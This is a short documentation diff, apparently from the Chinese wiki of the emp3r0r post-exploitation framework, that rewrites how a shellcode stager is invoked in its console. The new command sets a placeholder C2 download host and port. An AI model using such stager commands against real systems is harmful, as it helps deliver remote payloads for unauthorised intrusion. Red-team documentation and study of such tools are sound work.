@@ -122,10 +122,7 @@ generate --type linux_executable --arch amd64
 
 ```bash
 # 在 emp3r0r 控制台中
-use shellcode_stager
-set DOWNLOAD_HOST your.c2.ip
-set DOWNLOAD_PORT 8080
-run
+shellcode_stager --DOWNLOAD_HOST your.c2.ip --DOWNLOAD_PORT 8080
 ```
 
 有关使用和自定义 stager 的详细说明，请参阅 [Linux Stager](<Linux-Stager-(zh‐CN)>) 页面。
